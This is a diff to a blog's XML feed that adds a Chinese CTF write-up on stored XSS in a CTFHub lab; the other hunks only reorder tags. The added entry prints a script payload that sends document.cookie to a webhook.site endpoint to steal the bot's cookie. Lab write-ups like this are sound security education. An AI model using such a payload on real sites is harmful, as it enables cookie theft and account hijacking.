@@ -4,6 +4,35 @@
   
   
   <entry>
+    <title>XSS储存型</title>
+    <link href="/Crow.github.io/2026/11/27/XSS%E5%82%A8%E5%AD%98%E5%9E%8B/"/>
+    <url>/Crow.github.io/2026/11/27/XSS%E5%82%A8%E5%AD%98%E5%9E%8B/</url>
+    
+    <content type="html"><![CDATA[<p>工具:Webhook</p><p>环境:Ctfhub实战平台</p><p>内容:cat the flag</p><p>原理:输入的数据会被存进数据库,无论谁访问这个页面,都会触发你留下来的代码(所以在Bot那里,直接上传基础的网页网址就行)</p><h2 id="一-进入环境"><a href="#一-进入环境" class="headerlink" title="一,进入环境"></a>一,进入环境</h2><p>有两个输入框Change name,Send URL to bot</p><img width="2478" height="1482" alt="734b24614a6df8ea175174e766489918" src="https://github.com/user-attachments/assets/f8dcf06e-1298-47f7-a52d-6c549fc19990" /><h2 id="二-上传带有恶意-Payload-的-URL"><a href="#二-上传带有恶意-Payload-的-URL" class="headerlink" title="二,上传带有恶意 Payload 的 URL"></a>二,上传带有恶意 Payload 的 URL</h2><figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-keyword">new</span> <span class="hljs-title class_">Image</span>().<span class="hljs-property">src</span>=<span class="hljs-string">&#x27;https://webhook.site/***************?cookie=&#x27;</span>+<span class="hljs-variable language_">document</span>.<span class="hljs-property">cookie</span></span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span><br></code></pre></td></tr></table></figure><p>这一段代码是获取Cookie</p><h2 id="三-然后将原网页的URL复制提交给Bot"><a href="#三-然后将原网页的URL复制提交给Bot" class="headerlink" title="三,然后将原网页的URL复制提交给Bot"></a>三,然后将原网页的URL复制提交给Bot</h2><img width="2480" height="1358" alt="47cf7ab7a796789ce8a4adac6e7b7f63" src="https://github.com/user-attachments/assets/33b734fb-c606-4466-bdbe-0366b8a2b9ee" /><h2 id="四-在Webhook查看结果"><a href="#四-在Webhook查看结果" class="headerlink" title="四,在Webhook查看结果"></a>四,在Webhook查看结果</h2><img width="1274" height="140" alt="5153aba71c03932bfb176d478ffd614a" src="https://github.com/user-attachments/assets/45b7da7a-72ea-4779-896e-8a774ff33b8d" /><p>成功返回flag</p><p><strong>与反射型做个对比:</strong> 反射型输入的数据，服务器直接“反射”回给你，不会存数据库。所以你必须把带有 <code>?name=payload</code> 的完整长 URL 发给 Bot;而储存型会将数据存入数据库,直接访问原来的URL就会生效.</p><hr><p>⚠️ 声明：本文涉及的攻击技术仅供网络安全学习与授权测试（如CTF靶场）使用。严禁用于任何未授权的真实网络环境，否则将触犯法律！</p>]]></content>
+    
+    
+    <categories>
+      
+      <category>XSS</category>
+      
+    </categories>
+    
+    
+    <tags>
+      
+      <tag>XSS</tag>
+      
+      <tag>CTF</tag>
+      
+      <tag>Web</tag>
+      
+    </tags>
+    
+  </entry>
+  
+  
+  
+  <entry>
     <title>XSS反射型</title>
     <link href="/Crow.github.io/2026/11/26/XSS%E5%8F%8D%E5%B0%84%E5%9E%8B/"/>
     <url>/Crow.github.io/2026/11/26/XSS%E5%8F%8D%E5%B0%84%E5%9E%8B/</url>
@@ -109,9 +138,9 @@
       
       <tag>CTF</tag>
       
-      <tag>Burp Suite</tag>
-      
       <tag>文件上传</tag>
+      
+      <tag>Burp Suite</tag>
       
     </tags>
     
@@ -138,9 +167,9 @@
       
       <tag>CTF</tag>
       
-      <tag>Burp Suite</tag>
-      
       <tag>文件上传</tag>
+      
+      <tag>Burp Suite</tag>
       
     </tags>
     
@@ -167,9 +196,9 @@
       
       <tag>Web</tag>
       
-      <tag>小专栏</tag>
-      
       <tag>Apache</tag>
+      
+      <tag>小专栏</tag>
       
     </tags>
     
@@ -227,9 +256,9 @@
       
       <tag>Web</tag>
       
-      <tag>信息读取</tag>
-      
       <tag>小专栏</tag>
+      
+      <tag>信息读取</tag>
       
     </tags>
     
@@ -256,9 +285,9 @@
       
       <tag>CTF</tag>
       
-      <tag>Burp Suite</tag>
-      
       <tag>文件上传</tag>
+      
+      <tag>Burp Suite</tag>
       
     </tags>
     
@@ -405,9 +434,9 @@
     
     <tags>
       
-      <tag>Burp Suite</tag>
-      
       <tag>文件上传</tag>
+      
+      <tag>Burp Suite</tag>
       
       <tag>Pikachu</tag>
       
@@ -436,9 +465,9 @@
     
     <tags>
       
-      <tag>Burp Suite</tag>
-      
       <tag>文件上传</tag>
+      
+      <tag>Burp Suite</tag>
       
       <tag>Curl</tag>
       
